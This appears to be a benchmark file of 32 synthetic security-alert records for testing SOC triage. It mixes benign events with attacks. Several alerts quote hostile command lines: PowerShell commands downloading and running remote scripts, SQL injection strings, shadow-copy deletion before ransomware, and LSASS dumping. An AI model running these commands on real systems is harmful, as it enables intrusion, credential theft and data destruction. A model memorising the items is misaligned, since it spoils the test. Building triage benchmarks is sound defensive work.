@@ -1,0 +1,258 @@
+[
+  {
+    "id": "bench-001",
+    "timestamp": "2026-12-01T01:12:04Z",
+    "agent": {"id": "001", "name": "prod-auth-srv-01", "ip": "10.20.1.15"},
+    "rule": {"id": "5712", "level": 12, "description": "SSHD brute force trying to get access to the system (52 failed password attempts).", "mitre": {"id": ["T1110"]}},
+    "data": {"srcip": "185.220.101.45", "dstip": "10.20.1.15", "srcuser": "root", "protocol": "SSH"},
+    "full_log": "Failed password for root from 185.220.101.45 port 49812 ssh2 (52 attempts)"
+  },
+  {
+    "id": "bench-002",
+    "timestamp": "2026-12-01T01:28:40Z",
+    "agent": {"id": "002", "name": "win-fin-wks-09", "ip": "10.20.4.109"},
+    "rule": {"id": "91802", "level": 14, "description": "Suspicious PowerShell execution with EncodedCommand downloading payload from C2 domain.", "mitre": {"id": ["T1059.001", "T1105"]}},
+    "data": {"srcip": "10.20.4.109", "dstip": "91.215.85.142", "domain": "update-telemetry-cdn.ru", "srcuser": "CORP\\j.somsak", "process": "powershell.exe", "command_line": "powershell.exe -NoP -W Hidden -Enc SQBFAFgA downloadstring", "file_hash": "44d88612fea8a8f36de82e1278abb02f"},
+    "full_log": "Sysmon EventID 1: powershell.exe -NoP -W Hidden -Enc connecting to update-telemetry-cdn.ru"
+  },
+  {
+    "id": "bench-003",
+    "timestamp": "2026-12-01T01:45:19Z",
+    "agent": {"id": "002", "name": "win-fin-wks-09", "ip": "10.20.4.109"},
+    "rule": {"id": "92055", "level": 15, "description": "LSASS memory access detected indicating credential dumping (Mimikatz).", "mitre": {"id": ["T1003.001"]}},
+    "data": {"srcip": "10.20.4.109", "srcuser": "CORP\\j.somsak", "process": "rundll32.exe", "file_hash": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855"},
+    "full_log": "Sysmon EventID 10: Process accessed lsass.exe with GrantedAccess 0x1010"
+  },
+  {
+    "id": "bench-004",
+    "timestamp": "2026-12-01T02:05:11Z",
+    "agent": {"id": "003", "name": "web-portal-nginx-01", "ip": "10.20.2.50"},
+    "rule": {"id": "31103", "level": 11, "description": "SQL Injection attempt detected targeting /api/v1/users/search.", "mitre": {"id": ["T1190"]}},
+    "data": {"srcip": "45.155.205.233", "dstip": "10.20.2.50", "protocol": "HTTPS", "command_line": "GET /api/v1/users/search?id=1' UNION SELECT username,password_hash FROM users--"},
+    "full_log": "45.155.205.233 GET /api/v1/users/search?id=1' UNION SELECT username,password_hash FROM users--"
+  },
+  {
+    "id": "bench-005",
+    "timestamp": "2026-12-01T02:34:10Z",
+    "agent": {"id": "005", "name": "fileshare-srv-02", "ip": "10.20.5.22"},
+    "rule": {"id": "87901", "level": 15, "description": "Mass file modification and shadow copy deletion (vssadmin.exe delete shadows /all /quiet) - Ransomware behavior.", "mitre": {"id": ["T1486", "T1490"]}},
+    "data": {"srcip": "10.20.5.22", "srcuser": "CORP\\j.somsak", "process": "vssadmin.exe", "command_line": "vssadmin.exe delete shadows /all /quiet && lockbit.exe", "file_hash": "275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f"},
+    "full_log": "Ransomware .lockbit encryption and vssadmin delete shadows detected on fileshare-srv-02"
+  },
+  {
+    "id": "bench-006",
+    "timestamp": "2026-12-01T02:51:03Z",
+    "agent": {"id": "003", "name": "web-portal-nginx-01", "ip": "10.20.2.50"},
+    "rule": {"id": "5402", "level": 12, "description": "Successful sudo execution by www-data accessing /etc/shadow.", "mitre": {"id": ["T1548.003"]}},
+    "data": {"srcip": "10.20.2.50", "srcuser": "www-data", "process": "sudo", "command_line": "sudo /bin/cat /etc/shadow"},
+    "full_log": "sudo: www-data : COMMAND=/bin/cat /etc/shadow"
+  },
+  {
+    "id": "bench-007",
+    "timestamp": "2026-12-01T03:05:12Z",
+    "source": "CICIDS2017-Flow",
+    "agent": {"id": "006", "name": "fw-edge-01"},
+    "rule": {"id": "100201", "level": 10, "description": "Network Port Scan and Service Enumeration detected (SYN Scan across 120 ports).", "mitre": {"id": ["T1046"]}},
+    "data": {"srcip": "103.145.12.88", "dstip": "10.20.2.50", "protocol": "TCP"},
+    "full_log": "Firewall SYN_SCAN: 103.145.12.88 scanned 120 ports on 10.20.2.50"
+  },
+  {
+    "id": "bench-008",
+    "timestamp": "2026-12-01T03:18:45Z",
+    "source": "Splunk-BOTS",
+    "agent": {"id": "007", "name": "win-eng-wks-15"},
+    "rule": {"id": "100305", "level": 13, "description": "DNS Tunneling / C2 Beacon activity to Cobalt Strike domain.", "mitre": {"id": ["T1071.004"]}},
+    "data": {"srcip": "10.20.4.115", "dstip": "8.8.8.8", "domain": "c2-beacon-dropper.xyz", "srcuser": "CORP\\n.wichai", "protocol": "DNS"},
+    "full_log": "DNS Query for high-entropy subdomain a8f991c2b.c2-beacon-dropper.xyz (340 queries/min)"
+  },
+  {
+    "id": "bench-009",
+    "timestamp": "2026-12-01T03:40:22Z",
+    "source": "Splunk-BOTS",
+    "agent": {"id": "005", "name": "fileshare-srv-02"},
+    "rule": {"id": "100490", "level": 14, "description": "Outbound SMB Lateral Movement using PsExec service installation.", "mitre": {"id": ["T1021.002", "T1569.002"]}},
+    "data": {"srcip": "10.20.4.109", "dstip": "10.20.5.22", "srcuser": "CORP\\j.somsak", "file_hash": "44d88612fea8a8f36de82e1278abb02f", "protocol": "SMB"},
+    "full_log": "EventID 7045: New service PSEXESVC installed on fileshare-srv-02"
+  },
+  {
+    "id": "bench-010",
+    "timestamp": "2026-12-01T03:55:10Z",
+    "source": "CICIDS2017-Flow",
+    "agent": {"id": "004", "name": "db-core-postgres-01"},
+    "rule": {"id": "100510", "level": 12, "description": "Large Outbound Data Exfiltration over HTTPS to external IP (2.4 GB transferred).", "mitre": {"id": ["T1041"]}},
+    "data": {"srcip": "10.20.3.10", "dstip": "194.26.135.77", "domain": "mega-drop-storage.top", "srcuser": "postgres", "protocol": "HTTPS"},
+    "full_log": "NetFlow Alert: 10.20.3.10 gb transferred 2.4 to 194.26.135.77:443 (mega-drop-storage.top)"
+  },
+  {
+    "id": "bench-011",
+    "timestamp": "2026-12-01T04:10:00Z",
+    "agent": {"id": "008", "name": "win-hr-wks-04"},
+    "rule": {"id": "91810", "level": 13, "description": "Suspicious PowerShell Invoke-WebRequest with hidden window style downloading stage2 payload."},
+    "data": {"srcip": "10.20.4.88", "dstip": "91.215.85.142", "domain": "update-telemetry-cdn.ru", "command_line": "powershell.exe -w hidden -Command Invoke-WebRequest http://update-telemetry-cdn.ru/stage2.ps1"},
+    "full_log": "Sysmon EventID 1: powershell.exe -w hidden downloading stage2 from 91.215.85.142"
+  },
+  {
+    "id": "bench-012",
+    "timestamp": "2026-12-01T04:22:15Z",
+    "agent": {"id": "009", "name": "db-prod-02"},
+    "rule": {"id": "5712", "level": 12, "description": "Multiple failed password attempts (brute force SSH attack) from Tor exit node."},
+    "data": {"srcip": "185.220.101.45", "dstip": "10.20.3.15", "srcuser": "admin", "protocol": "SSH"},
+    "full_log": "Failed password for admin from 185.220.101.45 port 55201 ssh2"
+  },
+  {
+    "id": "bench-013",
+    "timestamp": "2026-12-01T04:30:05Z",
+    "agent": {"id": "003", "name": "api-gw-01"},
+    "rule": {"id": "31105", "level": 12, "description": "Web Application SQL Injection exploit probing /api/v2/orders."},
+    "data": {"srcip": "45.155.205.233", "dstip": "10.20.2.88", "command_line": "GET /api/v2/orders?filter=1' UNION SELECT null,table_name FROM information_schema.tables--"},
+    "full_log": "WAF: SQL Injection UNION SELECT from 45.155.205.233 on /api/v2/orders"
+  },
+  {
+    "id": "bench-014",
+    "timestamp": "2026-12-01T04:45:00Z",
+    "agent": {"id": "010", "name": "app-portal-02"},
+    "rule": {"id": "5403", "level": 13, "description": "Privilege escalation attempt: apache user executed sudo to read /etc/shadow."},
+    "data": {"srcip": "10.20.2.90", "srcuser": "apache", "process": "sudo", "command_line": "sudo cat /etc/shadow"},
+    "full_log": "sudo: apache : COMMAND=/bin/cat /etc/shadow"
+  },
+  {
+    "id": "bench-015",
+    "timestamp": "2026-12-01T05:00:12Z",
+    "agent": {"id": "011", "name": "erp-storage-01"},
+    "rule": {"id": "87950", "level": 16, "description": "Ransomware mass encryption burst (.lockbit) with Volume Shadow Copy deletion."},
+    "data": {"srcip": "10.20.5.33", "srcuser": "CORP\\svc_erp", "command_line": "vssadmin.exe delete shadows /all /quiet", "file_hash": "275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f"},
+    "full_log": "Ransomware .lockbit and vssadmin delete shadows on erp-storage-01"
+  },
+  {
+    "id": "bench-016",
+    "timestamp": "2026-12-01T05:15:30Z",
+    "agent": {"id": "012", "name": "ad-dc-01"},
+    "rule": {"id": "92088", "level": 15, "description": "Credential Dumping: procdump64.exe reading lsass.exe memory on Domain Controller."},
+    "data": {"srcip": "10.20.1.2", "srcuser": "CORP\\svc_deploy", "process": "procdump64.exe", "command_line": "procdump64.exe -ma lsass.exe C:\\Temp\\lsass.dmp", "file_hash": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855"},
+    "full_log": "Sysmon EventID 10: procdump64.exe accessed lsass.exe on ad-dc-01"
+  },
+  {
+    "id": "bench-017",
+    "timestamp": "2026-12-01T05:30:00Z",
+    "agent": {"id": "013", "name": "win-dev-wks-03"},
+    "rule": {"id": "91820", "level": 7, "description": "PowerShell script executed in-memory IEX DownloadString loader from uncategorized host."},
+    "data": {"srcip": "10.20.4.60", "srcuser": "CORP\\dev03", "process": "powershell.exe", "command_line": "powershell.exe iex (New-Object Net.WebClient).DownloadString('http://198.51.100.44/init.ps1')"},
+    "full_log": "Sysmon EventID 1: powershell.exe iex DownloadString from 198.51.100.44"
+  },
+  {
+    "id": "bench-018",
+    "timestamp": "2026-12-01T05:45:00Z",
+    "agent": {"id": "003", "name": "web-portal-nginx-01"},
+    "rule": {"id": "31101", "level": 6, "description": "Possible web parameter anomaly on /api/v1/health from external client."},
+    "data": {"srcip": "203.0.113.77", "dstip": "10.20.2.50", "command_line": "GET /api/v1/health?q=1 OR 1=1"},
+    "full_log": "203.0.113.77 GET /api/v1/health?q=1%20OR%201=1 HTTP/1.1 400"
+  },
+  {
+    "id": "bench-019",
+    "timestamp": "2026-12-01T06:00:00Z",
+    "agent": {"id": "004", "name": "db-core-postgres-01"},
+    "rule": {"id": "5501", "level": 4, "description": "PAM: Login session opened for user backup_svc during scheduled maintenance window.", "groups": ["pam", "authentication_success"]},
+    "data": {"srcip": "10.20.1.5", "dstip": "10.20.3.10", "srcuser": "backup_svc", "protocol": "SSH"},
+    "full_log": "pam_unix(sshd:session): session opened for user backup_svc from 10.20.1.5"
+  },
+  {
+    "id": "bench-020",
+    "timestamp": "2026-12-01T06:10:00Z",
+    "agent": {"id": "012", "name": "dc-corp-01"},
+    "rule": {"id": "100112", "level": 5, "description": "Multiple failed Kerberos pre-authentication attempts (User typo suspected - 3 attempts)."},
+    "data": {"srcip": "10.20.6.44", "dstip": "10.20.1.10", "srcuser": "CORP\\p.kanok", "protocol": "Kerberos"},
+    "full_log": "EventID 4771: Kerberos pre-authentication failed for CORP\\p.kanok (3 attempts)"
+  },
+  {
+    "id": "bench-021",
+    "timestamp": "2026-12-01T06:20:00Z",
+    "agent": {"id": "014", "name": "win-ops-01"},
+    "rule": {"id": "1001", "level": 3, "description": "PowerShell Get-Service routine inventory check executed by IT admin."},
+    "data": {"srcip": "10.20.1.25", "srcuser": "CORP\\ops_admin", "process": "powershell.exe", "command_line": "powershell.exe -Command Get-Service | Select-Object Name,Status"},
+    "full_log": "Sysmon EventID 1: powershell.exe -Command Get-Service executed by CORP\\ops_admin"
+  },
+  {
+    "id": "bench-022",
+    "timestamp": "2026-12-01T14:39:57.123+0700",
+    "agent": {"id": "002", "name": "win-endpoint", "ip": "127.0.0.1"},
+    "rule": {"id": "61104", "level": 3, "description": "Windows service start type changed", "groups": ["windows", "windows_system"]},
+    "data": {"win": {"system": {"computer": "LAPTOP-AHQD2T1A", "eventID": "7040", "channel": "System", "severityValue": "INFORMATION"}, "eventdata": {"param1": "Background Intelligent Transfer Service", "param2": "demand start", "param3": "auto start", "serviceName": "BITS"}}}
+  },
+  {
+    "id": "bench-023",
+    "timestamp": "2026-12-01T14:41:00+0700",
+    "agent": {"id": "002", "name": "win-endpoint", "ip": "127.0.0.1"},
+    "rule": {"id": "19005", "level": 5, "description": "SCA summary: CIS Microsoft Windows 11 Enterprise Benchmark: Firewall Domain Logging Failed", "groups": ["sca"]},
+    "data": {"sca": {"policy": "CIS Microsoft Windows 11 Enterprise Benchmark", "check": {"id": "26012", "title": "Ensure Windows Firewall Domain: Logging: Log dropped packets is set to Yes", "result": "failed"}}}
+  },
+  {
+    "id": "bench-024",
+    "timestamp": "2026-12-01T14:45:00+0700",
+    "agent": {"id": "002", "name": "win-endpoint", "ip": "127.0.0.1"},
+    "rule": {"id": "61104", "level": 3, "description": "Windows service start type changed", "groups": ["windows", "windows_system"]},
+    "data": {"win": {"system": {"computer": "LAPTOP-AHQD2T1A", "eventID": "7040", "channel": "System", "severityValue": "INFORMATION"}, "eventdata": {"param1": "Microsoft Defender Antivirus Service", "param2": "demand start", "param3": "auto start", "serviceName": "WinDefend"}}}
+  },
+  {
+    "id": "bench-025",
+    "timestamp": "2026-12-01T07:05:00Z",
+    "agent": {"id": "015", "name": "win-mkt-wks-02"},
+    "rule": {"id": "1001", "level": 3, "description": "Standard outbound HTTPS request to vendor marketing portal."},
+    "data": {"srcip": "10.20.4.30", "domain": "assets.partner-portal.xyz", "srcuser": "CORP\\mkt01", "protocol": "HTTPS"},
+    "full_log": "Proxy ALLOW: CORP\\mkt01 accessed https://assets.partner-portal.xyz/brochure.pdf"
+  },
+  {
+    "id": "bench-026",
+    "timestamp": "2026-12-01T07:15:00Z",
+    "agent": {"id": "003", "name": "web-portal-nginx-01"},
+    "rule": {"id": "31100", "level": 3, "description": "Internal monitoring agent curl health probe returned HTTP 200."},
+    "data": {"srcip": "10.20.0.50", "dstip": "10.20.2.50", "srcuser": "nagios", "command_line": "curl -fsS http://10.20.2.50/healthz"},
+    "full_log": "10.20.0.50 GET /healthz HTTP/1.1 200 (monitoring probe)"
+  },
+  {
+    "id": "bench-027",
+    "timestamp": "2026-12-01T07:25:00Z",
+    "agent": {"id": "016", "name": "cache-redis-01"},
+    "rule": {"id": "5502", "level": 4, "description": "PAM: Login session closed for maint_svc after scheduled maintenance."},
+    "data": {"srcip": "10.20.1.5", "dstip": "10.20.3.20", "srcuser": "maint_svc", "protocol": "SSH"},
+    "full_log": "pam_unix(sshd:session): session closed for user maint_svc"
+  },
+  {
+    "id": "bench-028",
+    "timestamp": "2026-12-01T07:35:00Z",
+    "agent": {"id": "017", "name": "win-acc-wks-07"},
+    "rule": {"id": "60106", "level": 3, "description": "Windows Logon Success (Event ID 4624 Type 2 interactive unlock)."},
+    "data": {"win": {"system": {"computer": "ACC-WKS-07", "eventID": "4624", "channel": "Security"}}},
+    "full_log": "Windows Security EventID 4624: Interactive workstation unlock by CORP\\acc07"
+  },
+  {
+    "id": "bench-029",
+    "timestamp": "2026-12-01T07:45:00Z",
+    "agent": {"id": "018", "name": "win-ops-02"},
+    "rule": {"id": "91805", "level": 9, "description": "PowerShell execution policy bypass used for local IT disk audit script."},
+    "data": {"srcip": "10.20.1.30", "srcuser": "CORP\\it_helpdesk", "process": "powershell.exe", "command_line": "powershell.exe -ExecutionPolicy Bypass -File C:\\AdminScripts\\disk_audit.ps1"},
+    "full_log": "Sysmon EventID 1: powershell.exe -ExecutionPolicy Bypass -File C:\\AdminScripts\\disk_audit.ps1"
+  },
+  {
+    "id": "bench-030",
+    "timestamp": "2026-12-01T07:55:00Z",
+    "agent": {"id": "006", "name": "fw-edge-01"},
+    "rule": {"id": "100202", "level": 8, "description": "Network Port Scan detected from internal vulnerability scanner subnet."},
+    "data": {"srcip": "10.20.0.99", "dstip": "10.20.2.50", "srcuser": "nessus_svc", "protocol": "TCP"},
+    "full_log": "Internal vulnerability scanner 10.20.0.99 performed TCP SYN enumeration on 10.20.2.50"
+  },
+  {
+    "id": "bench-031",
+    "timestamp": "2026-12-01T08:05:00Z",
+    "agent": {"id": "019", "name": "win-hr-wks-01"},
+    "rule": {"id": "19005", "level": 4, "description": "SCA summary: CIS Microsoft Windows 11 Benchmark: Enforce password history check failed.", "groups": ["sca"]},
+    "data": {"sca": {"policy": "CIS Microsoft Windows 11 Enterprise Benchmark", "check": {"id": "10014", "title": "Ensure Enforce password history is set to 24 or more password(s)", "result": "failed"}}}
+  },
+  {
+    "id": "bench-032",
+    "timestamp": "2026-12-01T08:15:00Z",
+    "agent": {"id": "020", "name": "win-sales-wks-05"},
+    "rule": {"id": "1001", "level": 2, "description": "Standard DNS query to public resolver 8.8.8.8."},
+    "data": {"srcip": "10.20.4.71", "dstip": "8.8.8.8", "protocol": "DNS"},
+    "full_log": "DNS query from 10.20.4.71 to 8.8.8.8 for www.microsoft.com"
+  }
+]
